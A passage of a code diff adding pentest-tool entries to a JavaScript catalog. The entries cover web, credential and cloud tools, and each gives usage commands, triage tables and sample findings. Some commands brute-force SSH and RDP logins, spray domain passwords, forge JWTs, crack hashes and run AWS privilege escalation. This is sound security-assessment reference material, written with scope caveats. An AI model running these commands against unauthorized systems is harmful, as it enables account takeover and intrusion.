+ tag:"Fingerprint services behind open ports \u2014 what is actually running, not just the port number.",
+ what:"Takes a list of host:port pairs (e.g. from naabu) and identifies the real service and protocol behind each \u2014 HTTP, SSH, RDP, databases, Redis, and more \u2014 including unauthenticated/exposed services. Bridges port scanning and targeted testing.",
+ links:[["GitHub","https://github.com/praetorian-inc/fingerprintx"],["Read","HackTricks"]],
+ install:`go install github.com/praetorian-inc/fingerprintx/cmd/fingerprintx@latest`,
+ usage:`fingerprintx -t 10.0.0.5:6379\nnaabu -host 10.0.0.0/24 -silent | fingerprintx --json`,
+ check:["Exposed databases/caches (Redis, Mongo, Elastic) without auth","Management/remote services on unexpected ports","Service versions to map to known CVEs","Unexpected services indicating shadow IT"],
+ findings:[["Unauthenticated database/cache exposed","TP","Direct data exposure","Confirm no-auth access safely (read-only)"],["Service + version maps to a known CVE","NV","Lead","Confirm version + test safely"],["Expected service on expected port","INFO","Context","Document"],["Port open but service benign","FP","No exposure","Document"]],
+ validate:`# confirm an exposed service responds without auth (read-only, in scope)\nredis-cli -h 10.0.0.5 ping`,
+ ex:{t:"Unauthenticated Redis Instance Exposed on the Network",a:"10.0.0.5:6379",e:"fingerprintx identified an exposed Redis service; a read-only PING/INFO confirmed it accepts commands without authentication.",i:"An unauthenticated data store allows reading/altering cached data and can enable further compromise.",s:"H",r:"Require authentication; bind to localhost/private interfaces; firewall the port; enable protected mode."}},
+
+{id:"retirejs",name:"retire.js",cat:"fingerprint",sub:"Vulnerable JS libs",status:null,
+ tag:"Detect JavaScript libraries with known vulnerabilities in a site or codebase.",
+ what:"Scans a website or codebase for JavaScript/Node libraries with publicly known vulnerabilities, matching detected versions against a vulnerability database. Surfaces risky front-end dependencies (old jQuery, Angular, etc.) that version fingerprinting alone would miss.",
+ links:[["GitHub","https://github.com/RetireJS/retire.js"],["Read","OWASP Testing Guide"]],
+ install:`npm install -g retire`,
+ usage:`retire --path ./app\nretire --js --outputformat json\n# browser extension also available for live sites`,
+ check:["Known-vulnerable front-end libraries and versions","Whether the vulnerable code path is actually reachable","Transitive/bundled libraries not obvious from the page","Severity + public exploit availability for each hit"],
+ findings:[["Library version matches a known-exploitable CVE reachable in the app","NV","Strong lead","Confirm the vulnerable feature is used/reachable"],["Vulnerable lib present but code path unused","NV","Lower risk \u2014 context matters","Assess reachability"],["Version actually patched","FP","Not vulnerable","Confirm exact version"],["Library inventory only","INFO","Context","Document"]],
+ validate:`# confirm the flagged library version in the served assets and that the vulnerable feature is used`,
+ ex:{t:"Known-Vulnerable JavaScript Library in Production",a:"https://example.com (bundled JS)",e:"retire.js flagged an outdated front-end library version matching a public XSS/prototype-pollution advisory; the version is confirmed in the served bundle.",i:"Vulnerable client-side libraries can enable XSS or other client-side attacks against users.",s:"M",r:"Upgrade the library; automate dependency scanning in CI; add Subresource Integrity."}},
+
+/* ============ SECTION O — WEB APP ============ */
+{id:"burpsuite",name:"Burp Suite",cat:"webapp",sub:"Web proxy / scanner",status:null,
+ tag:"The industry-standard intercepting proxy for manual and automated web app testing.",
+ what:"The core web app testing platform: intercept and tamper requests (Proxy), replay and fuzz (Repeater/Intruder), map the app, and scan for vulnerabilities (Pro). Most manual web testing runs through Burp. Community is free; Pro adds the scanner and automation.",
+ links:[["Site","https://portswigger.net/burp"],["Kali","burpsuite"]],
+ install:`sudo apt install burpsuite\n# or download from portswigger.net; install the Burp CA cert in the browser`,
+ usage:`# proxy the browser (127.0.0.1:8080) via FoxyProxy\n# Proxy > intercept, send to Repeater (Ctrl+R) to tamper + replay\n# Intruder to fuzz a parameter; Pro: run an active scan on in-scope hosts`,
+ check:["Set scope so you never test out-of-scope hosts","Tamper parameters/headers/cookies to probe authz and injection","Review the sitemap for hidden endpoints and params","Use Repeater to confirm findings reproducibly before reporting"],
+ findings:[["Tampered request confirms a real flaw (IDOR, injection)","TP","Reproduced in Repeater","Show request/response proof"],["Scanner flags a potential issue","NV","Needs manual confirmation","Reproduce by hand in Repeater"],["Scanner false positive","FP","Not reproducible","Verify manually before reporting"],["Interesting endpoint, no weakness yet","INFO","Context","Document"]],
+ validate:`# reproduce any finding in Repeater with a minimal request and capture the response`,
+ ex:{t:"Broken Access Control Confirmed via Request Tampering",a:"https://example.com/api/account/<id>",e:"In Burp Repeater, changing the account id in an authenticated request returned another user's data, reproduced consistently.",i:"Users can access data belonging to other accounts (broken object-level authorization).",s:"H",r:"Enforce per-object authorization server-side; test access control; avoid predictable identifiers."}},
+
+{id:"zap",name:"OWASP ZAP",cat:"webapp",sub:"Web app scanner",status:null,
+ tag:"Free, open-source web proxy and scanner \u2014 passive + active scanning with automation.",
+ what:"The OWASP web app security scanner and proxy: intercept and spider an app, run passive and active scans, fuzz, and automate via its API/CLI for CI. A capable free alternative/companion to Burp, strong for baseline scans and pipeline integration.",
+ links:[["Site","https://www.zaproxy.org"],["Kali","zaproxy"]],
+ install:`sudo apt install zaproxy\n# or docker: docker pull ghcr.io/zaproxy/zaproxy:stable`,
+ usage:`zaproxy    # GUI: proxy, spider, then active scan in-scope\n# headless baseline scan:\ndocker run ghcr.io/zaproxy/zaproxy zap-baseline.py -t https://example.com`,
+ check:["Define context/scope before active scanning","Active scan only authorized, non-production-sensitive targets","Confirm each alert manually \u2014 scanners over-report","Use the baseline scan in CI for regression checks"],
+ findings:[["Active scan + manual repro confirms a vuln","TP","Reproduced","Show the proof request/response"],["Alert raised, needs confirmation","NV","Scanner lead","Reproduce manually"],["Low-confidence alert not reproducible","FP","Scanner noise","Verify before reporting"],["Informational alert","INFO","Context","Document"]],
+ validate:`# reproduce a ZAP alert manually (Request Editor / curl) before reporting`,
+ ex:{t:"Reflected XSS Identified by Active Scan",a:"https://example.com/search?q=",e:"ZAP active scan flagged reflected XSS on the q parameter; a crafted payload was manually confirmed to execute script in the response.",i:"Reflected XSS enables script execution in a victim's browser via a crafted link.",s:"M",r:"Context-aware output encoding; input validation; Content-Security-Policy."}},
+
+{id:"nikto",name:"Nikto",cat:"webapp",sub:"Web server scanner",status:null,
+ tag:"Scan web servers for dangerous files, outdated software and common misconfigurations.",
+ what:"A classic web server scanner that checks for thousands of known-dangerous files/CGIs, outdated server versions, insecure headers and default content. Noisy but fast for a baseline sweep of a web server's low-hanging misconfigurations.",
+ links:[["GitHub","https://github.com/sullo/nikto"],["Kali","nikto"]],
+ install:`sudo apt install nikto`,
+ usage:`nikto -h https://example.com\nnikto -h https://example.com -p 443 -ssl -o nikto.html -Format htm`,
+ check:["Dangerous/default files and directories reported","Outdated server/software version banners","Missing or weak security headers","Verify each hit \u2014 Nikto is prone to false positives"],
+ findings:[["Default/sensitive file confirmed present","TP","Real exposure","curl the path to confirm"],["Outdated server with a known CVE","NV","Version lead","Confirm version + CVE"],["Reported file returns 404/soft-404","FP","False positive","curl to verify"],["Header note","INFO","Context","Document"]],
+ validate:`curl -sI https://example.com/<reported-path>\ncurl -s https://example.com/<reported-path> | head`,
+ ex:{t:"Sensitive Default File Exposed on Web Server",a:"https://example.com/<path>",e:"Nikto reported a default/sensitive file; curl confirmed it returns 200 with sensitive content (e.g. server status or a config sample).",i:"Exposed default/sensitive files leak configuration or aid further attacks.",s:"M",r:"Remove default content; restrict sensitive paths; keep the server patched."}},
+
+{id:"wpscan",name:"WPScan",cat:"webapp",sub:"WordPress scanner",status:null,
+ tag:"Enumerate WordPress core, plugins, themes and users, and flag known vulnerabilities.",
+ what:"A WordPress-focused scanner: fingerprints core/plugin/theme versions, enumerates users, finds exposed config/backup files, and (with an API token) maps versions to known vulnerabilities. The go-to for the very common WordPress target.",
+ links:[["GitHub","https://github.com/wpscanteam/wpscan"],["Kali","wpscan"]],
+ install:`sudo apt install wpscan\nwpscan --update`,
+ usage:`wpscan --url https://example.com --enumerate vp,u\nwpscan --url https://example.com --api-token <TOKEN> --enumerate vp`,
+ check:["Vulnerable plugin/theme/core versions (confirm reachable)","Enumerated usernames for later password attacks","Exposed wp-config backups, debug logs, db dumps","Weak/default admin at wp-login (test only if authorized)"],
+ findings:[["Vulnerable plugin version with a public exploit","NV","Strong lead","Confirm version + test the issue safely"],["Username enumeration succeeds","NV","Aids credential attacks","Note; pair with spray if in scope"],["Exposed wp-config backup","TP","Possible secret exposure","curl to confirm contents"],["Version matched but patched","FP","Not vulnerable","Confirm exact version"]],
+ validate:`curl -s https://example.com/wp-content/plugins/<plugin>/readme.txt | grep -i 'stable tag'`,
+ ex:{t:"Vulnerable WordPress Plugin Exposes the Site",a:"https://example.com (plugin)",e:"WPScan identified an outdated plugin version matching a public vulnerability; the version is confirmed via the plugin readme.",i:"A vulnerable plugin can lead to data exposure, XSS or site compromise depending on the flaw.",s:"H",r:"Update/remove the plugin; enable auto-updates; minimise plugins; monitor advisories."}},
+
+{id:"dalfox",name:"dalfox",cat:"webapp",sub:"XSS scanner",status:null,
+ tag:"Fast, parameter-aware XSS scanner with DOM and reflected detection plus verification.",
+ what:"A fast Go-based XSS scanner that analyzes parameters, injects context-aware payloads, and verifies reflection/execution to cut false positives. Pairs with crawlers/param finders to test a whole app's input surface for XSS efficiently.",
+ links:[["GitHub","https://github.com/hahwul/dalfox"],["Read","OWASP Testing Guide"]],
+ install:`go install github.com/hahwul/dalfox/v2@latest`,
+ usage:`dalfox url 'https://example.com/search?q=1'\ncat params.txt | dalfox pipe\ndalfox url '...' -b your-collab.example   # blind XSS callback`,
+ check:["Confirm reflection context (HTML, attribute, JS) for each hit","Verify the payload actually executes, not just reflects","Blind XSS needs an out-of-band callback to confirm","Scope to authorized hosts and avoid spraying real users"],
+ findings:[["Payload reflects and executes (verified)","TP","Confirmed XSS","Show the executing payload"],["Reflected but encoded/non-executing","FP","Not exploitable","Confirm context"],["Blind callback fires","TP","Confirmed blind XSS","Show the OOB interaction"],["Parameter reflects, needs review","NV","Lead","Verify execution"]],
+ validate:`# open the crafted URL and confirm script execution, or confirm the blind callback`,
+ ex:{t:"Reflected XSS in Search Parameter",a:"https://example.com/search?q=",e:"dalfox injected a context-aware payload into q and verified script execution in the rendered response.",i:"Reflected XSS enables browser-side code execution via a crafted link, risking session theft.",s:"M",r:"Context-aware output encoding; input validation; CSP; HttpOnly cookies."}},
+
+{id:"arjun",name:"Arjun",cat:"webapp",sub:"Parameter discovery",status:null,
+ tag:"Find hidden HTTP parameters an endpoint accepts but does not document.",
+ what:"Discovers hidden GET/POST/JSON parameters that an endpoint quietly processes \u2014 by diffing responses to a large parameter wordlist. Surfaces undocumented inputs (debug, admin, redirect, id) that often hide IDOR, SSRF, injection or hidden features.",
+ links:[["GitHub","https://github.com/s0md3v/Arjun"],["Read","OWASP Testing Guide"]],
+ install:`pipx install arjun`,
+ usage:`arjun -u https://example.com/api/item\narjun -u https://example.com/api/item -m POST\narjun -i live.txt -oJ params.json`,
+ check:["Hidden params that influence authz or data (id, user, role)","Debug/admin/feature-flag parameters","Redirect/url params (SSRF/open-redirect candidates)","Test each discovered param for injection/IDOR"],
+ findings:[["Hidden param changes authz/data (e.g. id, debug)","NV","Strong lead","Test the param for IDOR/injection"],["Hidden redirect/url param","NV","SSRF/open-redirect candidate","Test safely in scope"],["Param accepted but no effect","INFO","Context","Document"],["No hidden params found","FP","Nothing discovered","Document"]],
+ validate:`# test a discovered parameter for impact, e.g. IDOR\ncurl -s 'https://example.com/api/item?id=2' -H 'Cookie: <session>'`,
+ ex:{t:"Hidden Parameter Enables IDOR",a:"https://example.com/api/item (id param)",e:"Arjun discovered an undocumented id parameter; supplying another value returned data belonging to a different user.",i:"An undocumented input bypasses the intended access flow, exposing other users' data.",s:"H",r:"Enforce authorization on every input/object; remove debug params; validate all parameters."}},
+
+{id:"jwttool",name:"jwt_tool",cat:"webapp",sub:"JWT testing",status:null,
+ tag:"Inspect, tamper and attack JSON Web Tokens \u2014 alg confusion, weak secrets, claim abuse.",
+ what:"A toolkit for testing JWT implementations: decode and inspect claims, test for the alg:none bypass, RS/HS key-confusion, weak HMAC secrets (crack), and claim tampering (role/user). Essential wherever an app uses JWTs for auth or session state.",
+ links:[["GitHub","https://github.com/ticarpi/jwt_tool"],["Read","OWASP Testing Guide"]],
+ install:`git clone https://github.com/ticarpi/jwt_tool.git\ncd jwt_tool && pip install -r requirements.txt`,
+ usage:`python3 jwt_tool.py <JWT>                 # inspect\npython3 jwt_tool.py <JWT> -X a             # alg:none attack\npython3 jwt_tool.py <JWT> -C -d wordlist.txt   # crack HMAC secret`,
+ check:["alg:none accepted (signature not verified)","RS256/HS256 key confusion","Weak/guessable HMAC signing secret","Tampered claims (role, user, exp) accepted by the server"],
+ findings:[["Server accepts an alg:none or forged token","TP","Authentication bypass","Show the forged token being accepted"],["HMAC secret cracked from the token","TP","Weak signing key","Demonstrate a re-signed valid token"],["Tampered claim rejected","FP","Properly validated","Document the negative"],["Token decoded, no weakness yet","INFO","Context","Document"]],
+ validate:`# confirm the server accepts the tampered/forged token on a protected endpoint\ncurl -s -H 'Authorization: Bearer <forged>' https://example.com/api/me`,
+ ex:{t:"Authentication Bypass via JWT alg:none",a:"https://example.com (JWT auth)",e:"jwt_tool crafted a token with alg set to none and a modified role claim; the server accepted it and granted elevated access.",i:"Attackers can forge tokens to impersonate users or escalate privileges, bypassing authentication.",s:"C",r:"Pin and verify the algorithm server-side; reject alg:none; use strong keys; validate all claims."}},
+
+{id:"caido",name:"Caido",cat:"webapp",sub:"Modern web proxy",status:null,
+ tag:"A fast, lightweight intercepting proxy \u2014 a modern alternative to Burp for web testing.",
+ what:"A modern web security proxy with interception, replay, automation and a clean workflow, running as a desktop or client/server setup. A lighter, fast alternative to Burp for manual web app testing, with a free tier.",
+ links:[["Site","https://caido.io"],["Docs","https://docs.caido.io"]],
+ install:`# download from caido.io (desktop or CLI/server), then set the browser proxy + install the CA`,
+ usage:`# proxy the browser through Caido, intercept requests\n# use Replay to tamper + resend; Automate/Workflows to fuzz in-scope endpoints`,
+ check:["Scope to authorized hosts before testing","Tamper requests/params in Replay to probe authz + injection","Review the sitemap/HTTP history for hidden endpoints","Confirm findings reproducibly before reporting"],
+ findings:[["Tampered request confirms a flaw","TP","Reproduced in Replay","Show request/response proof"],["Automated workflow flags an issue","NV","Needs manual confirmation","Reproduce by hand"],["Not reproducible","FP","Likely noise","Verify manually"],["Endpoint of interest","INFO","Context","Document"]],
+ validate:`# reproduce any finding in Replay with a minimal request and capture the response`,
+ ex:{t:"Access Control Flaw Found via Request Replay",a:"https://example.com/api/<resource>",e:"Replaying an authenticated request with a modified identifier in Caido returned another user's resource, reproduced consistently.",i:"Broken access control exposing other users' data.",s:"H",r:"Enforce per-object authorization server-side; test access control; avoid predictable IDs."}},
+
+/* ============ SECTION P — PASSWORDS & CREDS ============ */
+{id:"hashcat",name:"Hashcat",cat:"creds",sub:"GPU password cracking",status:null,
+ tag:"The fastest password hash cracker \u2014 GPU-accelerated, huge hash-type and attack support.",
+ what:"GPU-accelerated password recovery supporting hundreds of hash types and attack modes (wordlist, rules, mask, combinator). Used to assess the strength of recovered hashes (from dumps, Kerberoasting, captures) and demonstrate weak-password risk.",
+ links:[["GitHub","https://github.com/hashcat/hashcat"],["Kali","hashcat"]],
+ install:`sudo apt install hashcat\nhashcat -b     # benchmark`,
+ usage:`hashcat -m 0 hashes.txt rockyou.txt                 # MD5 + wordlist\nhashcat -m 1000 ntlm.txt rockyou.txt -r rules/best64.rule\nhashcat -m 13100 kerb.txt rockyou.txt               # Kerberoast TGS`,
+ check:["Use the correct -m hash mode for the hash type","Only crack hashes you are authorized to test","Report how fast/how many cracked (weak-password evidence)","Handle recovered plaintext securely; do not retain unnecessarily"],
+ findings:[["Many hashes crack quickly with a basic wordlist","TP","Weak password policy / reuse","Report crack rate + representative examples"],["A privileged account's hash cracks","TP","High-impact weak credential","Confirm the account + access"],["Strong hashes resist cracking","INFO","Good posture","Document"],["Wrong mode / no cracks","FP","Methodology issue, not a finding","Fix mode + retry"]],
+ validate:`hashcat -m <mode> hashes.txt wordlist.txt --show   # list cracked hashes`,
+ ex:{t:"Weak Password Policy Evidenced by Rapid Cracking",a:"recovered hash set (authorized)",e:"Hashcat cracked a large share of recovered NTLM hashes within minutes using a common wordlist and rules, including a privileged account.",i:"Weak, guessable passwords enable account takeover and lateral movement once any hash is obtained.",s:"H",r:"Enforce long passphrases + MFA; block breached/common passwords; monitor for cracking-friendly hashes."}},
+
+{id:"john",name:"John the Ripper",cat:"creds",sub:"Password cracking",status:null,
+ tag:"Versatile CPU password cracker with broad format support and handy *2john extractors.",
+ what:"A flexible password cracker (jumbo build) covering a huge range of hash and file formats, with companion *2john tools to extract crackable hashes from ZIP, PDF, SSH keys, KeePass and more. Strong where you need format breadth or GPU is unavailable.",
+ links:[["GitHub","https://github.com/openwall/john"],["Kali","john"]],
+ install:`sudo apt install john`,
+ usage:`zip2john secret.zip > zip.hash\njohn --wordlist=rockyou.txt zip.hash\njohn --show zip.hash`,
+ check:["Use the right *2john extractor for the file type","Only crack material you are authorized to test","Report what cracked and how easily","Protect recovered secrets; delete when done"],
+ findings:[["Password-protected file/hash cracks easily","TP","Weak protection","Show the cracked result"],["SSH key passphrase cracked","TP","Weak key protection","Confirm + report"],["Strong secret resists cracking","INFO","Good posture","Document"],["Unsupported format / no crack","FP","Methodology","Adjust approach"]],
+ validate:`john --show <hashfile>`,
+ ex:{t:"Weakly Protected Archive Credentials Recovered",a:"backup.zip (authorized sample)",e:"zip2john + John recovered the archive password from a common wordlist in seconds, exposing the files inside.",i:"Weak file/password protection means sensitive archives are trivially opened if obtained.",s:"M",r:"Use strong passphrases and proper encryption; avoid password-only protection for sensitive data."}},
+
+{id:"hydra",name:"Hydra",cat:"creds",sub:"Online brute-force",status:null,
+ tag:"Fast parallel online login brute-forcer across many protocols (SSH, RDP, HTTP, FTP...).",
+ what:"Performs online password guessing against network services \u2014 SSH, RDP, FTP, SMB, HTTP forms, databases and more \u2014 in parallel. Used (carefully, within scope) to demonstrate weak or default credentials on exposed login services.",
+ links:[["GitHub","https://github.com/vanhauser-thc/thc-hydra"],["Kali","hydra"]],
+ install:`sudo apt install hydra`,
+ usage:`hydra -l admin -P rockyou.txt ssh://10.0.0.5\nhydra -L users.txt -P pass.txt rdp://10.0.0.5\nhydra -l admin -P pass.txt example.com http-post-form '/login:user=^USER^&pass=^PASS^:Invalid'`,
+ check:["Confirm the target + service are in scope before any guessing","Mind lockout policy \u2014 throttle (-t) to avoid locking accounts","Prefer small, targeted lists over huge brute-force","Record which credential worked, not the whole attempt log"],
+ findings:[["Valid credential found on an exposed service","TP","Weak/guessable or default creds","Confirm login + note the account"],["Default credentials work","TP","Default creds in use","Confirm + report"],["Lockout triggered, no success","NV","Inconclusive \u2014 adjust approach","Retest with care or note availability risk"],["All attempts fail","FP","No weak creds found","Document"]],
+ validate:`# confirm the found credential logs in interactively (e.g. ssh) within scope`,
+ ex:{t:"Default Credentials on Exposed Remote Service",a:"10.0.0.5 (SSH)",e:"Hydra found a working default/weak credential on the exposed SSH service; the login was confirmed interactively.",i:"Default or weak credentials on an exposed service grant direct access to the host.",s:"H",r:"Change defaults; enforce strong passwords + MFA; restrict/limit login exposure; rate-limit auth."}},
+
+{id:"medusa",name:"Medusa",cat:"creds",sub:"Parallel brute-force",status:null,
+ tag:"Modular, parallel online login brute-forcer \u2014 a fast alternative to Hydra.",
+ what:"A speedy, modular, parallel login brute-forcer for network services (SSH, SMB, HTTP, FTP, databases). Similar role to Hydra with a module-based design; handy as an alternative when a particular protocol behaves better here.",
+ links:[["GitHub","https://github.com/jmk-foofus/medusa"],["Kali","medusa"]],
+ install:`sudo apt install medusa`,
+ usage:`medusa -h 10.0.0.5 -u admin -P rockyou.txt -M ssh\nmedusa -H hosts.txt -U users.txt -P pass.txt -M smbnt`,
+ check:["Confirm scope + mind account lockout before guessing","Throttle threads to avoid lockouts/DoS","Use targeted lists, not blind brute-force","Record the working credential and host"],
+ findings:[["Valid credential recovered","TP","Weak/default credential","Confirm login + account"],["Default creds accepted","TP","Default creds in use","Confirm + report"],["Lockouts, inconclusive","NV","Adjust approach","Retest carefully"],["No success","FP","No weak creds","Document"]],
+ validate:`# confirm the recovered credential authenticates interactively, in scope`,
+ ex:{t:"Weak Credentials on an Internal Service",a:"10.0.0.5 (service)",e:"Medusa recovered a valid weak credential for an internal service; the login was confirmed within scope.",i:"Weak credentials on internal services enable access and lateral movement.",s:"H",r:"Enforce strong, unique passwords + MFA; lockout thresholds; restrict service exposure."}},
+
+{id:"kerbrute",name:"Kerbrute",cat:"creds",sub:"AD user enum / spray",status:null,
+ tag:"Fast Kerberos pre-auth abuse to enumerate valid AD usernames and spray passwords quietly.",
+ what:"Uses Kerberos pre-authentication to enumerate valid Active Directory usernames and to password-spray \u2014 fast and relatively quiet (fewer logged failures than SMB). Early internal-engagement step to build a valid user list and find weak passwords without heavy noise.",
+ links:[["GitHub","https://github.com/ropnop/kerbrute"],["Read","HackTricks"]],
+ install:`# download the release binary from GitHub, or:\ngo install github.com/ropnop/kerbrute@latest`,
+ usage:`kerbrute userenum -d corp.local --dc 10.0.0.1 users.txt\nkerbrute passwordspray -d corp.local --dc 10.0.0.1 users.txt 'Season2026!'`,
+ check:["Enumerate valid usernames before spraying","ONE password across many users (avoid lockout), mind policy","Time sprays to the lockout window","Record valid users + any confirmed credential"],
+ findings:[["Password spray finds a valid AD credential","TP","Weak/common password in the domain","Confirm the account + access"],["Valid usernames enumerated","NV","Aids later attacks","Note; feed to spray/roast"],["Lockout policy blocks spraying","NV","Inconclusive","Respect policy; note as a control"],["No valid users/creds","FP","Nothing found","Document"]],
+ validate:`# confirm a sprayed credential works (e.g. via nxc smb) within scope`,
+ ex:{t:"Weak Domain Password Found via Spraying",a:"corp.local (Active Directory)",e:"After enumerating valid users with Kerbrute, a single common password sprayed across them yielded a valid domain credential.",i:"A single weak domain password gives an authenticated foothold for enumeration and escalation.",s:"H",r:"Enforce strong passphrases + MFA; ban seasonal/common passwords; monitor pre-auth failures."}},
+
+{id:"cewl",name:"CeWL",cat:"creds",sub:"Wordlist generator",status:null,
+ tag:"Spider a target site to build a custom wordlist from its own vocabulary.",
+ what:"Crawls a target website and extracts words to build a bespoke wordlist tuned to the organization's own terms, products and jargon \u2014 far more effective for targeted password guessing than a generic list. Feeds Hydra/Hashcat/Kerbrute for context-aware attacks.",
+ links:[["GitHub","https://github.com/digininja/CeWL"],["Kali","cewl"]],
+ install:`sudo apt install cewl`,
+ usage:`cewl -d 2 -m 6 -w words.txt https://example.com\ncewl --with-numbers -w words.txt https://example.com`,
+ check:["Tune depth/min-length to the target","Combine with rules (hashcat/john) for mutations","Use for targeted guessing within scope only","The output is input material \u2014 findings come from the attack it feeds"],
+ findings:[["Custom list cracks passwords a generic list missed","TP","Predictable org-themed passwords","Report via the cracking/spray result it enabled"],["List generated, nothing cracked","INFO","Context","Document"],["Site too small for a useful list","FP","Low value","Note"],["Sensitive terms surfaced on the site","NV","Possible info leak","Review the source page"]],
+ validate:`# use the generated list with hashcat/hydra/kerbrute and confirm any resulting credential`,
+ ex:{t:"Organization-Themed Passwords Cracked via Custom Wordlist",a:"recovered hashes (authorized)",e:"A CeWL wordlist built from the corporate site, plus rules, cracked passwords that a generic list missed \u2014 users had chosen company/product-themed passwords.",i:"Predictable, org-themed passwords are easily guessed in targeted attacks.",s:"M",r:"Enforce passphrases + MFA; block company/product terms; raise password awareness."}},
+
+{id:"nth",name:"Name-That-Hash",cat:"creds",sub:"Hash identification",status:null,
+ tag:"Identify the likely type of an unknown hash before you try to crack it.",
+ what:"Analyzes an unknown hash and suggests the most likely types, with the matching Hashcat/John modes \u2014 so you pick the right cracking mode instead of guessing. A small but time-saving first step whenever you recover an unidentified hash.",
+ links:[["GitHub","https://github.com/HashPals/Name-That-Hash"],["Read","HackTricks"]],
+ install:`pipx install name-that-hash`,
+ usage:`nth -t '5f4dcc3b5aa765d61d8327deb882cf99'\nnth -f hashes.txt`,
+ check:["Use the suggested mode to drive hashcat/john","Consider multiple candidate types if ambiguous","It identifies, it does not crack \u2014 pair with a cracker","Confirm by a successful crack with the suggested mode"],
+ findings:[["Hash type identified, enabling a successful crack","INFO","Supporting step","Report via the cracking result"],["Ambiguous hash, multiple candidates","INFO","Try each candidate mode","Document"],["Not a recognised hash","FP","Maybe not a hash","Re-examine the artifact"],["Rare format identified","INFO","Context","Document"]],
+ validate:`# confirm by cracking with the suggested hashcat mode`,
+ ex:{t:"(Supporting tool \u2014 identification step)",a:"recovered unknown hash",e:"Name-That-Hash identified the hash format and suggested the correct Hashcat mode, enabling the subsequent crack.",i:"Correctly identifying the hash type is a prerequisite for efficient cracking.",s:"L",r:"N/A \u2014 methodology aid; the finding is the weak credential it helps recover."}},
+
+/* ============ SECTION Q — CLOUD ============ */
+{id:"scoutsuite",name:"ScoutSuite",cat:"cloud",sub:"Multi-cloud audit",status:null,
+ tag:"Audit AWS, Azure and GCP configuration against best practice and output an HTML report.",
+ what:"A multi-cloud security auditing tool that uses read-only API access to collect configuration across AWS/Azure/GCP and flags risky settings \u2014 public storage, over-permissive IAM, exposed services, weak logging \u2014 in a browsable HTML report. The go-to posture review for a cloud engagement.",
+ links:[["GitHub","https://github.com/nccgroup/ScoutSuite"],["Read","HackTricks Cloud"]],
+ install:`pipx install scoutsuite`,
+ usage:`scout aws                         # uses your configured AWS profile\nscout gcp --project-id <id>\nscout azure --cli                 # then open the HTML report`,
+ check:["Public storage buckets/blobs and snapshots","Over-permissive IAM roles/policies (wildcards, admin)","Security groups / firewall rules open to the internet","Disabled logging, unencrypted data, old keys"],
+ findings:[["Public storage bucket with sensitive data","TP","Data exposure","Confirm access to the object (read-only)"],["IAM policy grants wildcard admin","NV","Excessive privilege \u2014 confirm impact","Assess the privilege path"],["Security group open 0.0.0.0/0 on admin port","TP","Internet-exposed management","Confirm the port is reachable"],["Best-practice note, low risk","INFO","Hardening","Document"]],
+ validate:`# confirm a flagged public object is actually readable (read-only), within scope\naws s3 ls s3://<bucket> --no-sign-request`,
+ ex:{t:"Publicly Accessible Cloud Storage Exposes Data",a:"s3://example-prod-backups",e:"ScoutSuite flagged a public bucket; an unauthenticated read-only listing confirmed it exposes backup files.",i:"Public cloud storage can leak sensitive data to anyone on the internet.",s:"H",r:"Block public access; apply least-privilege bucket policies; enable logging + encryption; audit regularly."}},
+
+{id:"prowler",name:"Prowler",cat:"cloud",sub:"Cloud posture scan",status:null,
+ tag:"Hundreds of security checks across AWS/Azure/GCP mapped to CIS and compliance frameworks.",
+ what:"An open-source cloud security tool running hundreds of checks against AWS/Azure/GCP, mapped to CIS benchmarks and compliance frameworks (PCI, HIPAA, etc.). Great for compliance-aligned posture assessments and finding misconfigurations at scale.",
+ links:[["GitHub","https://github.com/prowler-cloud/prowler"],["Read","HackTricks Cloud"]],
+ install:`pipx install prowler`,
+ usage:`prowler aws\nprowler aws --compliance cis_2.0_aws\nprowler gcp --project-ids <id>`,
+ check:["High/critical misconfig checks first","Public exposure + IAM findings","Encryption, logging and MFA gaps","Map results to the client's required framework"],
+ findings:[["Critical check fails (e.g. public DB, root without MFA)","TP","Confirmed misconfiguration","Confirm the exposed resource/setting"],["Compliance gap vs the required framework","NV","Needs context","Confirm applicability + impact"],["Informational/passed check","INFO","Context","Document"],["Finding not applicable to this account","FP","Out of scope/N-A","Exclude with rationale"]],
+ validate:`# confirm a critical finding against the live resource (read-only), in scope`,
+ ex:{t:"Root Account Without MFA",a:"AWS account (root)",e:"Prowler's CIS check flagged the root account as lacking MFA, confirmed in the account settings.",i:"An unprotected root account is a single point of total account compromise.",s:"H",r:"Enable hardware MFA on root; stop using root for daily tasks; use least-privilege IAM roles."}},
+
+{id:"pacu",name:"Pacu",cat:"cloud",sub:"AWS exploitation",status:null,
+ tag:"AWS exploitation framework \u2014 enumerate, escalate privileges and pivot with modular attacks.",
+ what:"The AWS exploitation framework: given a set of (authorized) AWS keys, its modules enumerate the account, find privilege-escalation paths, abuse misconfigurations, and pivot \u2014 the offensive counterpart to posture scanners. Used to demonstrate real impact from a cloud foothold.",
+ links:[["GitHub","https://github.com/RhinoSecurityLabs/pacu"],["Read","HackTricks Cloud"]],
+ install:`pipx install pacu`,
+ usage:`pacu\n# in the session:\nimport_keys --all\nrun iam__enum_permissions\nrun iam__privesc_scan`,
+ check:["Only run against authorized accounts/keys","Enumerate before any state-changing module","Prefer read/enum modules; avoid destructive actions","Document the privilege-escalation path proven"],
+ findings:[["A privilege-escalation path is confirmed","TP","Foothold to higher privilege","Show the escalation steps (safely)"],["Over-permissive key enables sensitive access","TP","Excessive privilege","Demonstrate minimal proof"],["No escalation path found","INFO","Good posture","Document"],["Module requires permissions not held","NV","Inconclusive","Note prerequisites"]],
+ validate:`# confirm the escalation with a minimal, read-only proof action, within scope`,
+ ex:{t:"IAM Privilege Escalation from a Low-Privilege Key",a:"AWS account (IAM)",e:"Pacu's privesc scan identified a policy-misconfiguration path; a minimal, authorized proof confirmed escalation from the low-privilege key to higher privileges.",i:"A limited foothold can be escalated to broad account control via IAM misconfiguration.",s:"H",r:"Remove dangerous IAM permissions (iam:PassRole, policy edits); least privilege; monitor IAM changes."}},
+
+{id:"cloudfox",name:"CloudFox",cat:"cloud",sub:"Cloud attack paths",status:null,
+ tag:"Find exploitable attack paths and sensitive info in AWS/Azure/GCP accounts from the CLI.",
+ what:"A CLI tool that helps penetration testers map a cloud account's attack surface \u2014 exposed endpoints, roles and permissions, secrets, and likely attack paths \u2014 from a foothold's read access. Answers questions like what can I do with these keys, and where are the crown jewels.",
+ links:[["GitHub","https://github.com/BishopFox/cloudfox"],["Read","HackTricks Cloud"]],
+ install:`# download the release binary from GitHub (brew install cloudfox on macOS)`,
